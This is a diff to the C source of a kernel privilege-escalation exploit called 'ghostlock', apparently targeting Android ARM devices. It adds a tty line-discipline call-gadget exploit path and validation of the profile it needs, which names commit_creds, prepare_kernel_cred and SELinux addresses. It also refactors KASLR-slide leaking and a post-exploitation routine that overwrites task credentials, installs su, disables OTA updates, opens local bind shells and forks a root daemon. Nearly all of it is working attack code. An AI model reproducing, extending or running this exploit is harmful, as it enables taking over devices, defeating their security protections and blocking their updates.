@@ -46,31 +46,31 @@ __asm__(".section .tbss,\"awT\",%nobits\n.balign 64\n.previous");
 
 static struct gl_profile g_profile;
 
-#define INIT_TASK (g_profile.init_task)
-#define PI_TASK (g_profile.pi_task)
-#define INIT_TASK_TASKS (INIT_TASK + g_profile.task_tasks_off)
-#define TASK_TASKS_OFF (g_profile.task_tasks_off)
-#define TASK_REAL_CRED_OFF (g_profile.task_real_cred_off)
-#define TASK_CRED_OFF (g_profile.task_cred_off)
-#define TASK_COMM_OFF (g_profile.task_comm_off)
-#define TSK_PRIO_SEED (g_profile.task_prio_off)
-#define TSK_PI_ZERO_LO (g_profile.task_pi_zero_off)
-#define TSK_PI_ZERO_HI (g_profile.task_pi_zero_end_off)
-#define TSK_PI_ANCHOR (g_profile.task_pi_blocked_off)
-#define PROFILE_THUMB (g_profile.thumb)
-#define MM_OBJS (g_profile.mm_objs)
-#define MM_SLAB_SHIFT (g_profile.mm_slab_shift)
-#define MM_SLAB_SIZE (1u << (g_profile.mm_slab_shift))
-#define MM_HARDCODE (g_profile.mm_hardcode)
-#define ASHMEM_FOPS (g_profile.ashmem_fops)
-#define ASHMEM_MISC_FOPS (g_profile.ashmem_misc_fops)
-#define ASHMEM_OPEN (g_profile.ashmem_open)
-#define ASHMEM_RELEASE (g_profile.ashmem_release)
-#define ASHMEM_IOCTL (g_profile.ashmem_ioctl)
-#define ASHMEM_MMAP (g_profile.ashmem_mmap)
-#define CONFIGFS_READ_FILE (g_profile.configfs_read_file)
-#define CONFIGFS_WRITE_FILE (g_profile.configfs_write_file)
-#define SELINUX_ENFORCING (g_profile.selinux_enforcing)
+#define INIT_TASK (g_profile.addr.init_task)
+#define PI_TASK (g_profile.addr.pi_task)
+#define INIT_TASK_TASKS (INIT_TASK + g_profile.layout.task_tasks_off)
+#define TASK_TASKS_OFF (g_profile.layout.task_tasks_off)
+#define TASK_REAL_CRED_OFF (g_profile.layout.task_real_cred_off)
+#define TASK_CRED_OFF (g_profile.layout.task_cred_off)
+#define TASK_COMM_OFF (g_profile.layout.task_comm_off)
+#define TSK_PRIO_SEED (g_profile.layout.task_prio_off)
+#define TSK_PI_ZERO_LO (g_profile.layout.task_pi_zero_off)
+#define TSK_PI_ZERO_HI (g_profile.layout.task_pi_zero_end_off)
+#define TSK_PI_ANCHOR (g_profile.layout.task_pi_blocked_off)
+#define PROFILE_THUMB (g_profile.exploit.thumb)
+#define MM_OBJS (g_profile.exploit.mm_objs)
+#define MM_SLAB_SHIFT (g_profile.exploit.mm_slab_shift)
+#define MM_SLAB_SIZE (1u << (g_profile.exploit.mm_slab_shift))
+#define MM_HARDCODE (g_profile.addr.mm_hardcode)
+#define ASHMEM_FOPS (g_profile.addr.ashmem_fops)
+#define ASHMEM_MISC_FOPS (g_profile.addr.ashmem_misc_fops)
+#define ASHMEM_OPEN (g_profile.addr.ashmem_open)
+#define ASHMEM_RELEASE (g_profile.addr.ashmem_release)
+#define ASHMEM_IOCTL (g_profile.addr.ashmem_ioctl)
+#define ASHMEM_MMAP (g_profile.addr.ashmem_mmap)
+#define CONFIGFS_READ_FILE (g_profile.addr.configfs_read_file)
+#define CONFIGFS_WRITE_FILE (g_profile.addr.configfs_write_file)
+#define SELINUX_ENFORCING (g_profile.addr.selinux_enforcing)
 #define ASHMEM_NAME_LEN 256
 #define ASHMEM_NAME_PREFIX_LEN 11u
 #define __ASHMEMIOC 0x77
@@ -80,9 +80,9 @@ static struct gl_profile g_profile;
 #define STAMP_NICE_A 19
 #define STAMP_NICE_B 18
 #define STAMP_WAIT_MS 30000u
-#define WAITER_CORE (g_profile.waiter_core)
-#define CONSUMER_CORE (g_profile.consumer_core)
-#define CONSUMER_DELAY_US (g_profile.consumer_delay_us)
+#define WAITER_CORE (g_profile.exploit.waiter_core)
+#define CONSUMER_CORE (g_profile.exploit.consumer_core)
+#define CONSUMER_DELAY_US (g_profile.exploit.consumer_delay_us)
 #define ROOT_SOCK_NAME "ghostlock"
 
 #define CRED_UID_OFF 0x04u
@@ -251,24 +251,18 @@ static int prepare_stack_stamp(void) {
         g_stamp_offset = (v >= 0 && v + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) ? v : -1;
         g_stamp_pin = -1;
     }
-    if ((env = getenv("GHOSTLOCK_STAMP_SYNC")) && *env && *env != '0') {
+    if (g_profile.exploit.stamp_sync) {
         g_stamp_sync = 1;
         info("stamp handshake enabled, holding each stamp stable for the walk");
     }
-    if ((env = getenv("GHOSTLOCK_STAMP_SWEEP_FAST")) && *env && *env != '0') {
+    if (g_profile.exploit.stamp_sweep_fast) {
         g_stamp_fast = 1;
         g_stamp_step = 8u;
         g_stamp_pin_budget = 2u;
-        if ((env = getenv("GHOSTLOCK_STAMP_STEP"))) {
-            int v = atoi(env);
-            if (v >= (int)STAMP_STEP && (unsigned)v < STAMP_LEN)
-                g_stamp_step = (unsigned)v;
-        }
-        if ((env = getenv("GHOSTLOCK_STAMP_PINBOOTS"))) {
-            int v = atoi(env);
-            if (v >= 1 && v <= (int)STAMP_PIN_BOOTS)
-                g_stamp_pin_budget = (unsigned)v;
-        }
+        if (g_profile.exploit.stamp_step >= STAMP_STEP && g_profile.exploit.stamp_step < STAMP_LEN)
+            g_stamp_step = g_profile.exploit.stamp_step;
+        if (g_profile.exploit.stamp_pin_budget >= 1u && g_profile.exploit.stamp_pin_budget <= STAMP_PIN_BOOTS)
+            g_stamp_pin_budget = g_profile.exploit.stamp_pin_budget;
         if (g_stamp_offset < 0 && g_stamp_pin < 0 && g_stamp_cursor == 0u &&
             STAMP_OFFSET_HINT + STAMP_WAITER_LEN <= STAMP_LEN)
             g_stamp_cursor = STAMP_OFFSET_HINT;
@@ -427,9 +421,9 @@ static int prepare_stack_stamp(void) {
         int v = atoi(env);
         g_stamp_offset = (v >= 0 && v + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) ? v : -1;
     }
-    if (g_stamp_offset < 0 && g_profile.stamp_cursor &&
-        g_profile.stamp_cursor + STAMP_WAITER_LEN <= STAMP_LEN) {
-        g_stamp_cursor = g_profile.stamp_cursor;
+    if (g_stamp_offset < 0 && g_profile.exploit.stamp_cursor &&
+        g_profile.exploit.stamp_cursor + STAMP_WAITER_LEN <= STAMP_LEN) {
+        g_stamp_cursor = g_profile.exploit.stamp_cursor;
         g_stamp_resume = 0;
     }
     if (g_stamp_offset < 0 && (env = getenv("GHOSTLOCK_STAMP_CURSOR"))) {
@@ -1454,18 +1448,83 @@ static int patch_client_credentials(int client_fd, const char *comm) {
     return patch_task_credentials(g_krw_fd, task, peer.uid, peer.gid);
 }
 
+static int validate_ldisc_profile(char *error, size_t error_size) {
+    if (GL_WORD != 4u) {
+        snprintf(error, error_size, "tty-ldisc-callgadget-v1 is an arm32 path");
+        return 0;
+    }
+    if (g_profile.exploit.kaslr) {
+        snprintf(error, error_size, "tty-ldisc-callgadget-v1 requires exploit.kaslr=0");
+        return 0;
+    }
+    const gl_word pointers[] = {
+        (gl_word)g_profile.addr.init_task,           (gl_word)g_profile.addr.selinux_enforcing,
+        (gl_word)g_profile.addr.tty_ldiscs,          (gl_word)g_profile.addr.ldisc_call_gadget,
+        (gl_word)g_profile.addr.prepare_kernel_cred, (gl_word)g_profile.addr.commit_creds,
+        (gl_word)g_profile.addr.write_scratch,       (gl_word)g_profile.addr.lock_anchor_base,
+        (gl_word)g_profile.addr.zero_word_gadget,
+    };
+    for (unsigned i = 0; i < sizeof(pointers) / sizeof(pointers[0]); i++)
+        if (!kernel_ptr(pointers[i])) {
+            snprintf(error, error_size, "ldisc profile has invalid kernel address %llx",
+                     GL_A(pointers[i]));
+            return 0;
+        }
+    if (!g_profile.layout.waiter_size || g_profile.layout.waiter_size > 0x80u ||
+        !g_profile.layout.mcast_copy_size || g_profile.layout.mcast_copy_size > 512u ||
+        (uint64_t)g_profile.layout.mcast_waiter_off + g_profile.layout.waiter_size >
+            g_profile.layout.mcast_copy_size) {
+        snprintf(error, error_size, "ldisc profile has bad stamp geometry");
+        return 0;
+    }
+    if (!g_profile.layout.lock_anchor_stride || (g_profile.layout.lock_anchor_stride & 3u) ||
+        g_profile.layout.lock_anchor_bytes < g_profile.layout.lock_anchor_stride) {
+        snprintf(error, error_size, "ldisc profile has bad lock anchor region");
+        return 0;
+    }
+    if (!g_profile.layout.mm_obj_size || (g_profile.layout.mm_obj_size & 0x3fu) || !MM_OBJS ||
+        (uint64_t)g_profile.layout.mm_obj_size * MM_OBJS > MM_SLAB_SIZE) {
+        snprintf(error, error_size, "ldisc profile has bad mm_struct geometry");
+        return 0;
+    }
+    const uint32_t offsets[] = {
+        g_profile.layout.ldisc_num_off,   g_profile.layout.ldisc_ioctl_off, g_profile.layout.task_prio_off,
+        g_profile.layout.task_flags_off,  g_profile.layout.task_pi_blocked_off,
+    };
+    for (unsigned i = 0; i < sizeof(offsets) / sizeof(offsets[0]); i++)
+        if (offsets[i] & 3u) {
+            snprintf(error, error_size, "ldisc profile has a misaligned offset %08x", offsets[i]);
+            return 0;
+        }
+    if (RECLAIM_FOPS_OFF + g_profile.layout.ldisc_ioctl_off + GL_WORD > RECLAIM_TASK_OFF ||
+        RECLAIM_TASK_OFF + g_profile.layout.task_pi_blocked_off + 4u > MM_SLAB_SIZE) {
+        snprintf(error, error_size, "ldisc profile offsets do not fit the reclaim page");
+        return 0;
+    }
+    long cpus = sysconf(_SC_NPROCESSORS_CONF);
+    if (cpus <= 0 || WAITER_CORE >= (uint32_t)cpus || CONSUMER_CORE >= (uint32_t)cpus ||
+        WAITER_CORE == CONSUMER_CORE || CONSUMER_DELAY_US < 1000u ||
+        CONSUMER_DELAY_US > 1000000u) {
+        snprintf(error, error_size, "ldisc profile has invalid CPU or timing parameters");
+        return 0;
+    }
+    return 1;
+}
+
 static int validate_loaded_profile(char *error, size_t error_size) {
-    if (!strcmp(g_profile.exploit_path, "ion-phys-v1")) {
+    if (!strcmp(g_profile.exploit.path, "tty-ldisc-callgadget-v1"))
+        return validate_ldisc_profile(error, error_size);
+    if (!strcmp(g_profile.exploit.path, "ion-phys-v1")) {
         if (!GL_ION_AVAILABLE) {
             snprintf(error, error_size, "ion-phys-v1 requires the arm64-kernel build");
             return 0;
         }
-        if (g_profile.kaslr) {
+        if (g_profile.exploit.kaslr) {
             snprintf(error, error_size, "ion-phys-v1 requires exploit.kaslr=0");
             return 0;
         }
-    } else if (strcmp(g_profile.exploit_path, "configfs-mm-reclaim-v1")) {
-        snprintf(error, error_size, "unsupported exploit path: %s", g_profile.exploit_path);
+    } else if (strcmp(g_profile.exploit.path, "configfs-mm-reclaim-v1")) {
+        snprintf(error, error_size, "unsupported exploit path: %s", g_profile.exploit.path);
         return 0;
     }
     const gl_word addresses[] = {
@@ -1509,8 +1568,8 @@ static int validate_loaded_profile(char *error, size_t error_size) {
     }
     if (TASK_REAL_CRED_OFF + GL_WORD != TASK_CRED_OFF ||
         TASK_CRED_OFF + GL_WORD != TASK_COMM_OFF ||
-        !kernel_ptr(g_profile.kernel_image_base) || !g_profile.kernel_size ||
-        g_profile.kernel_similarity_ppm > 1000000u) {
+        !kernel_ptr(g_profile.addr.kernel_image_base) || !g_profile.analysis.kernel_size ||
+        g_profile.analysis.kernel_similarity_ppm > 1000000u) {
         snprintf(error, error_size, "profile contains inconsistent layout metadata");
         return 0;
     }
@@ -1519,15 +1578,15 @@ static int validate_loaded_profile(char *error, size_t error_size) {
         ASHMEM_MMAP,       CONFIGFS_READ_FILE,   CONFIGFS_WRITE_FILE,
     };
     for (unsigned i = 0; i < sizeof(image_addresses) / sizeof(image_addresses[0]); i++)
-        if (image_addresses[i] < g_profile.kernel_image_base ||
-            image_addresses[i] - g_profile.kernel_image_base >= g_profile.kernel_size) {
+        if (image_addresses[i] < g_profile.addr.kernel_image_base ||
+            image_addresses[i] - g_profile.addr.kernel_image_base >= g_profile.analysis.kernel_size) {
             snprintf(error, error_size, "profile address %llx is outside its kernel image",
                      GL_A(image_addresses[i]));
             return 0;
         }
     if (SELINUX_ENFORCING != 0 &&
         (!kernel_ptr(SELINUX_ENFORCING) ||
-         SELINUX_ENFORCING - g_profile.kernel_image_base < g_profile.kernel_size)) {
+         SELINUX_ENFORCING - g_profile.addr.kernel_image_base < g_profile.analysis.kernel_size)) {
         snprintf(error, error_size, "profile selinux_enforcing %llx is not a .bss address",
                  GL_A(SELINUX_ENFORCING));
         return 0;
@@ -1627,24 +1686,24 @@ static void disable_ota(const struct gl_runtime *runtime) {
 }
 
 static uint64_t leak_bootid_slide(void) {
-    if (!g_profile.leak_sink || !g_profile.leak_value || !g_profile.leak_text_anchor ||
-        !g_profile.page_offset || g_profile.phys_load < g_profile.phys_offset) {
+    if (!g_profile.addr.leak_sink || !g_profile.addr.leak_value || !g_profile.addr.leak_text_anchor ||
+        !g_profile.addr.page_offset || g_profile.addr.phys_load < g_profile.addr.phys_offset) {
         info("profile has no boot_id leak gadget, trying perf sampling");
-        return gl_leak_kaslr_slide(g_profile.kernel_image_base);
+        return gl_leak_kaslr_slide(g_profile.addr.kernel_image_base);
     }
-    uint64_t value_alias = gl_dmap_alias(g_profile.page_offset, g_profile.kernel_image_base,
-                                         g_profile.phys_offset, g_profile.phys_load,
-                                         g_profile.leak_value);
-    uint64_t sink_alias = gl_dmap_alias(g_profile.page_offset, g_profile.kernel_image_base,
-                                        g_profile.phys_offset, g_profile.phys_load,
-                                        g_profile.leak_sink);
+    uint64_t value_alias = gl_dmap_alias(g_profile.addr.page_offset, g_profile.addr.kernel_image_base,
+                                         g_profile.addr.phys_offset, g_profile.addr.phys_load,
+                                         g_profile.addr.leak_value);
+    uint64_t sink_alias = gl_dmap_alias(g_profile.addr.page_offset, g_profile.addr.kernel_image_base,
+                                        g_profile.addr.phys_offset, g_profile.addr.phys_load,
+                                        g_profile.addr.leak_sink);
     if (value_alias < GL_HEAP_LOW || value_alias >= GL_HEAP_HIGH || sink_alias < GL_HEAP_LOW ||
         sink_alias >= GL_HEAP_HIGH) {
         bad("boot_id leak aliases 0x%llx 0x%llx fall outside the linear map",
             (unsigned long long)value_alias, (unsigned long long)sink_alias);
         return GL_SLIDE_BAD;
     }
-    g_leak_anchor = g_profile.leak_text_anchor;
+    g_leak_anchor = g_profile.addr.leak_text_anchor;
     info("boot_id leak writes loggers alias 0x%llx into boot_id data 0x%llx",
          (unsigned long long)value_alias, (unsigned long long)sink_alias);
 
@@ -1705,9 +1764,9 @@ static uint64_t leak_bootid_slide(void) {
 }
 
 static int relocate_profile_for_kaslr(void) {
-    if (!g_profile.kaslr)
+    if (!g_profile.exploit.kaslr)
         return 1;
-    if (!g_profile.kernel_image_base) {
+    if (!g_profile.addr.kernel_image_base) {
         bad("kaslr profile has no kernel_image_base to anchor the slide");
         return 0;
     }
@@ -1721,20 +1780,81 @@ static int relocate_profile_for_kaslr(void) {
         return 1;
     }
     good("kaslr slide 0x%llx", (unsigned long long)slide);
-    g_profile.init_task += slide;
-    g_profile.pi_task += slide;
-    g_profile.ashmem_fops += slide;
-    g_profile.ashmem_misc_fops += slide;
-    g_profile.ashmem_open += slide;
-    g_profile.ashmem_release += slide;
-    g_profile.ashmem_ioctl += slide;
-    g_profile.ashmem_mmap += slide;
-    g_profile.configfs_read_file += slide;
-    g_profile.configfs_write_file += slide;
-    g_profile.selinux_enforcing += slide;
-    g_profile.kernel_image_base += slide;
+    g_profile.addr.init_task += slide;
+    g_profile.addr.pi_task += slide;
+    g_profile.addr.ashmem_fops += slide;
+    g_profile.addr.ashmem_misc_fops += slide;
+    g_profile.addr.ashmem_open += slide;
+    g_profile.addr.ashmem_release += slide;
+    g_profile.addr.ashmem_ioctl += slide;
+    g_profile.addr.ashmem_mmap += slide;
+    g_profile.addr.configfs_read_file += slide;
+    g_profile.addr.configfs_write_file += slide;
+    g_profile.addr.selinux_enforcing += slide;
+    g_profile.addr.kernel_image_base += slide;
     return 1;
 }
+
+static int gl_finish_root(const struct gl_runtime *runtime, int no_shell, int want_menu) {
+    const char *su = gl_shell_install_su();
+    if (su) {
+        char why[192] = {0};
+        const char *on_path = gl_shell_bind_su(why, sizeof(why));
+        if (on_path) {
+            good("su at %s", on_path);
+        } else {
+            good("su at %s", su);
+            bad("cannot bind su onto PATH, %s", why);
+        }
+    } else {
+        bad("su install failed, use --shell for a root shell");
+    }
+    disable_ota(runtime);
+    const char *menu = gl_shell_write_menu();
+    if (menu)
+        info("utility menu at %s, open it with --menu", menu);
+    if (bind_listener >= 0)
+        info("bind shell on 127.0.0.1:%d, connect with nc from an adb shell", GL_BIND_SHELL_PORT);
+    if (lm_listener >= 0)
+        info("raw shell on 127.0.0.1:%d for launcher manager", GL_LM_SHELL_PORT);
+
+    pid_t daemon = fork();
+    if (daemon < 0) {
+        bad("cannot fork the root daemon, errno %d", errno);
+        return 4;
+    }
+    if (daemon == 0) {
+        setsid();
+        int dn = open("/dev/null", O_RDWR);
+        if (dn >= 0) {
+            dup2(dn, 0);
+            dup2(dn, 1);
+            dup2(dn, 2);
+        }
+        root_server();
+        _exit(0);
+    }
+    good("root ready, daemon pid %d", daemon);
+
+    if (no_shell)
+        return 0;
+
+    if (want_menu) {
+        gl_shell_exec_menu();
+        bad("cannot open the menu, the daemon still holds root");
+        return 5;
+    }
+
+    info("root shell, type exit to leave");
+
+    if (gl_shell_run_here() < 0) {
+        bad("cannot start a root shell, the daemon still holds root");
+        return 5;
+    }
+    return 0;
+}
+
+#include "gl_ldisc.h"
 
 int main(int argc, char **argv) {
     if (argc >= 1 && gl_shell_invoked_as_su(argv[0]))
@@ -1797,6 +1917,17 @@ int main(int argc, char **argv) {
     if (!relocate_profile_for_kaslr())
         return 2;
 
+    if (!strcmp(g_profile.exploit.path, "tty-ldisc-callgadget-v1")) {
+        if (g_profile.layout.mm_obj_size)
+            g_mm_obj_size = g_profile.layout.mm_obj_size;
+        g_reclaim_fill = gl_ldisc_fill_page;
+        if (!prepare_reclaimed_page()) {
+            bad("cannot prepare a writable kernel page");
+            return 2;
+        }
+        return gl_ldisc_root(&runtime, no_shell, want_menu);
+    }
+
     if (!prepare_stack_stamp()) {
 #if STAMP_SWEEP_METHODS
         if (!g_stamp_exhausted)
@@ -1806,7 +1937,7 @@ int main(int argc, char **argv) {
     }
 
 #if GL_ION_AVAILABLE
-    if (!strcmp(g_profile.exploit_path, "ion-phys-v1")) {
+    if (!strcmp(g_profile.exploit.path, "ion-phys-v1")) {
         if (!gl_ion_prepare_page()) {
             bad("cannot prepare the ion carrier page");
             return 2;
@@ -1893,60 +2024,5 @@ int main(int argc, char **argv) {
     if (getuid() != 0 || geteuid() != 0)
         return 3;
 
-    const char *su = gl_shell_install_su();
-    if (su) {
-        char why[192] = {0};
-        const char *on_path = gl_shell_bind_su(why, sizeof(why));
-        if (on_path) {
-            good("su at %s", on_path);
-        } else {
-            good("su at %s", su);
-            bad("cannot bind su onto PATH, %s", why);
-        }
-    } else {
-        bad("su install failed, use --shell for a root shell");
-    }
-    disable_ota(&runtime);
-    const char *menu = gl_shell_write_menu();
-    if (menu)
-        info("utility menu at %s, open it with --menu", menu);
-    if (bind_listener >= 0)
-        info("bind shell on 127.0.0.1:%d, connect with nc from an adb shell", GL_BIND_SHELL_PORT);
-    if (lm_listener >= 0)
-        info("raw shell on 127.0.0.1:%d for launcher manager", GL_LM_SHELL_PORT);
-
-    pid_t daemon = fork();
-    if (daemon < 0) {
-        bad("cannot fork the root daemon, errno %d", errno);
-        return 4;
-    }
-    if (daemon == 0) {
-        setsid();
-        int dn = open("/dev/null", O_RDWR);
-        if (dn >= 0) {
-            dup2(dn, 0);
-            dup2(dn, 1);
-            dup2(dn, 2);
-        }
-        root_server();
-        _exit(0);
-    }
-    good("root ready, daemon pid %d", daemon);
-
-    if (no_shell)
-        return 0;
-
-    if (want_menu) {
-        gl_shell_exec_menu();
-        bad("cannot open the menu, the daemon still holds root");
-        return 5;
-    }
-
-    info("root shell, type exit to leave");
-
-    if (gl_shell_run_here() < 0) {
-        bad("cannot start a root shell, the daemon still holds root");
-        return 5;
-    }
-    return 0;
+    return gl_finish_root(&runtime, no_shell, want_menu);
 }
